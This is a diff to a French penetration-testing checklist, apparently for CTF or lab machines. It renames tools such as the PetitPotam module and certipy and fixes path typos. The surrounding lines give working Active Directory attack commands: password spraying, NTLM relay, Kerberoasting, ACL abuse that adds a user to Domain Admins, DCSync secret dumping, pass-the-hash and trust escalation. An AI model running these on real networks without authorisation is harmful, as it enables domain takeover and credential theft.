@@ -40,7 +40,7 @@ Une case par test. Quand toutes les cases d'une phase sont cochées, la machine 
 - [ ] OS et noyau :: Linux uname -a ; cat /etc/os-release ; Windows systeminfo > systeminfo.txt puis python3 wes.py systeminfo.txt
 - [ ] OpenSSH, Apache/Nginx/IIS, PHP, Tomcat, bases de données :: une recherche par version relevée dans nmap (grep open nmap/detail.nmap)
 - [ ] Logiciels propriétaires (VPN, imprimante, BMC, firmware) :: relever nom et version dans la bannière, chercher NOM CVE sur exploit-db et GitHub
-- [ ] CVE réseau critiques :: nmap -p445 --script smb-vuln-ms17-010 $IP ; nxc smb $IP -u '' -p '' -M zerologon -M petitpotam -M nopac ; impacket-rpcdump $IP | grep -E 'MS-RPRN|MS-PAR' (PrintNightmare) ; BlueKeep : msfconsole -q -x "use auxiliary/scanner/rdp/cve_2019_0708_bluekeep; set RHOSTS $IP; run; exit"
+- [ ] CVE réseau critiques :: nmap -p445 --script smb-vuln-ms17-010 $IP ; nxc smb $IP -u '' -p '' -M zerologon -M coerce_plus -M nopac ; impacket-rpcdump $IP | grep -E 'MS-RPRN|MS-PAR' (PrintNightmare) ; BlueKeep : msfconsole -q -x "use auxiliary/scanner/rdp/cve_2019_0708_bluekeep; set RHOSTS $IP; run; exit"
 - [ ] Identifiants par défaut du produit :: chercher NOM default credentials dans la documentation de l'éditeur, puis nuclei -u URL -tags default-login
 
 ## 4. Services (ne cocher que ceux qui sont ouverts)
@@ -207,7 +207,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Responder et mitm6 :: sudo responder -I eth0 -dwv ; sudo mitm6 -d $DOMAIN ; hashs : hashcat -m 5600 netntlmv2.txt rockyou.txt {auto: responder}
 - [ ] Relai NTLM (pas de signature SMB) :: impacket-ntlmrelayx -t $DC -smb2support {auto: ntlmrelayx}
 - [ ] Horloge avec le DC (KRB_AP_ERR_SKEW) :: ntpdate -q $DC, ou faketime si > 5 min d'écart {auto: clock-check}
-- [ ] Signature SMB / LDAP :: nxc smb 10.10.10.0/24 --gen-relay-list relay.txt ; nxc ldap $DC -u user -p pass -M ldap-checker
+- [ ] Signature SMB / LDAP :: nxc smb 10.10.10.0/24 --gen-relay-list relay.txt ; nxc ldap $DC (signature et channel binding dans la bannière)
 - [ ] Politique de verrouillage lue avant tout spray :: nxc smb $DC -u '' -p '' --pass-pol ou rpcclient -U "" -N $DC -c getdompwinfo (noter le seuil et la fenêtre)
 - [ ] Spray d'un mot de passe courant :: nxc smb $DC -u users.txt -p 'Welcome2026!' --continue-on-success (un seul mot de passe par tour, pause entre les tours) {auto: nxc-spray}
 - [ ] SYSVOL et NETLOGON :: nxc smb $DC -u user -p pass -M gpp_password ; smbclient // $DC/SYSVOL -U user%pass -c 'recurse ON; prompt OFF; mget *' puis grep -ri cpassword . et gpp-decrypt CPASSWORD
@@ -218,21 +218,21 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Kerberoasting :: impacket-GetUserSPNs $DOMAIN/user:pass -dc-ip $DC -request -outputfile kerb.txt puis hashcat -m 13100 kerb.txt rockyou.txt {auto: kerberoast}
 - [ ] Collecte BloodHound CE :: bloodhound-ce-python -u user -p pass -d $DOMAIN -ns $DC -c All --zip ; importer le zip, marquer les comptes possédés "owned" {auto: bloodhound}
 - [ ] Chemins vers Domain Admins :: dans BloodHound CE, requêtes prédéfinies "Shortest Paths to Domain Admins", "Kerberoastable", "DCSync rights", puis clic droit sur le compte owned
-- [ ] ACL abusables :: bloodyAD --host $DC -d $DOMAIN -u user -p pass set password CIBLE 'Nouveau123!' ; bloodyAD --host $DC -d $DOMAIN -u user -p pass add groupMember 'Domain Admins' user ; certipy shadow auto -u user@$DOMAIN -p pass -account CIBLE -dc-ip $DC ; d'abord voir ce qui est modifiable : bloodyAD --host $DC -d $DOMAIN -u user -p pass get writable --detail {auto: bloodyad-writable}
-- [ ] ADCS :: certipy find -u user@$DOMAIN -p pass -dc-ip $DC -vulnerable -stdout (ESC1 à ESC8) {auto: certipy-find}
+- [ ] ACL abusables :: bloodyAD --host $DC -d $DOMAIN -u user -p pass set password CIBLE 'Nouveau123!' ; bloodyAD --host $DC -d $DOMAIN -u user -p pass add groupMember 'Domain Admins' user ; certipy-ad shadow auto -u user@$DOMAIN -p pass -account CIBLE -dc-ip $DC ; d'abord voir ce qui est modifiable : bloodyAD --host $DC -d $DOMAIN -u user -p pass get writable --detail {auto: bloodyad-writable}
+- [ ] ADCS :: certipy-ad find -u user@$DOMAIN -p pass -dc-ip $DC -vulnerable -stdout (ESC1 à ESC8) {auto: certipy-find}
 - [ ] MachineAccountQuota et délégation :: nxc ldap $DC -u user -p pass -M maq ; impacket-findDelegation $DOMAIN/user:pass -dc-ip $DC {auto: nxc-ldap,find-delegation}
 - [ ] LAPS, gMSA, descriptions :: nxc ldap $DC -u user -p pass -M laps ; nxc ldap $DC -u user -p pass --gmsa ; -M get-desc-users
 - [ ] DNS de l'AD :: adidnsdump -u '$DOMAIN\user' -p pass -r ldap://$DC (toutes les entrées, même cachées) {auto: adidnsdump}
 - [ ] Droits sur les partages :: nxc smb $DC -u user -p pass --shares (comparer avec la session nulle)
 - [ ] Creds testés sur tout le réseau :: nxc smb 10.10.10.0/24 -u user -p pass --continue-on-success (remplacer smb par winrm, rdp, mssql, ssh)
-- [ ] Vulnérabilités de DC :: nxc smb $DC -u user -p pass -M zerologon -M petitpotam -M nopac ; impacket-rpcdump $DC | grep -E 'MS-RPRN|MS-PAR' (PrintNightmare)
+- [ ] Vulnérabilités de DC :: nxc smb $DC -u user -p pass -M zerologon -M coerce_plus -M nopac ; impacket-rpcdump $DC | grep -E 'MS-RPRN|MS-PAR' (PrintNightmare)
 
 ### Après des droits élevés
 
 - [ ] Dump des secrets :: nxc smb $DC -u admin -p pass --sam --lsa --ntds ; impacket-secretsdump $DOMAIN/admin:pass@$DC {auto: secretsdump}
 - [ ] DCSync et hash krbtgt :: impacket-secretsdump $DOMAIN/admin:pass@$DC -just-dc-user krbtgt
 - [ ] Pass-the-Hash et Pass-the-Ticket :: nxc smb 10.10.10.0/24 -u administrator -H NTLM --local-auth ; impacket-getTGT $DOMAIN/user -hashes :NTLM puis export KRB5CCNAME=user.ccache
-- [ ] Trusts :: nxc ldap $DC -u user -p pass -M enum_trusts ; enfant vers parent : impacket-raiseChild -target-exec PARENT_DC $CHILD/admin ou impacket-ticketer ... -extra-sid SID_PARENT-519 hacker
+- [ ] Trusts :: nxc ldap $DC -u user -p pass --dc-list ; enfant vers parent : impacket-raiseChild -target-exec PARENT_DC $CHILD/admin ou impacket-ticketer ... -extra-sid SID_PARENT-519 hacker
 - [ ] Autres domaines et forêts :: bloodhound-ce-python -u user -p pass -d AUTRE_DOMAINE -dc DC2 -c All --zip --dns-tcp
 
 ## 7. Après accès : shell, privesc, credentials, pivot
@@ -251,7 +251,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] SUID / SGID :: find / -perm -4000 -type f 2>/dev/null ; find / -perm -2000 -type f 2>/dev/null
 - [ ] Capabilities :: getcap -r / 2>/dev/null
 - [ ] Cron et timers :: cat /etc/crontab; ls -la /etc/cron.* ; systemctl list-timers ; en direct : ./pspy64 (laisser tourner quelques minutes)
-- [ ] Fichiers modifiables et jokers :: find / -writable -type f -not -path '/proc/*' 2>/ dev/null | head -50 ; echo $PATH ; chercher tar *, chown *, rsync * dans les scripts root
+- [ ] Fichiers modifiables et jokers :: find / -writable -type f -not -path '/proc/*' 2>/dev/null | head -50 ; echo $PATH ; chercher tar *, chown *, rsync * dans les scripts root
 - [ ] Groupes dangereux :: id | grep -E 'docker|lxd|disk|adm'
 - [ ] Services locaux :: ss -tulnp puis curl http://127.0.0.1:PORT (tunnel si besoin)
 - [ ] NFS et sudo :: cat /etc/exports (no_root_squash) ; sudo -l | grep -E 'LD_PRELOAD| env_keep'
@@ -297,7 +297,7 @@ Variables : export DC=10.10.10.10 DOMAIN=corp.local. Mots de passe et noms à ad
 - [ ] Chaque utilisateur et mot de passe trouvés testés sur tous les services :: nxc smb $IP -u users.txt -p passwords.txt --no-bruteforce --continue-on-success (remplacer smb par ssh, rdp, winrm, ftp, mssql) et sur les panneaux web
 - [ ] Chaque hash NTLM en Pass-the-Hash avant de le craquer :: nxc smb $IP -u administrator -H NTLM ; impacket-psexec $DOMAIN/user@$IP -hashes :NTLM
 - [ ] Chaque clé privée sur chaque utilisateur et hôte :: ssh -i id_rsa -o IdentitiesOnly=yes user@$IP (utilisateurs de /etc/passwd)
-- [ ] Chaque nouveau nom d'hôte ou domaine :: echo "$IP nouveau.htb" | sudo tee -a / etc/hosts puis relancer httpx et le fuzzing de vhosts
+- [ ] Chaque nouveau nom d'hôte ou domaine :: echo "$IP nouveau.htb" | sudo tee -a /etc/hosts puis relancer httpx et le fuzzing de vhosts
 - [ ] Chaque port local découvert après accès :: ss -tulnp sur la cible, puis ssh -L 8080:127.0.0.1:PORT user@$IP (ou chisel) et tester depuis ta machine
 
 ### Contrôle de couverture
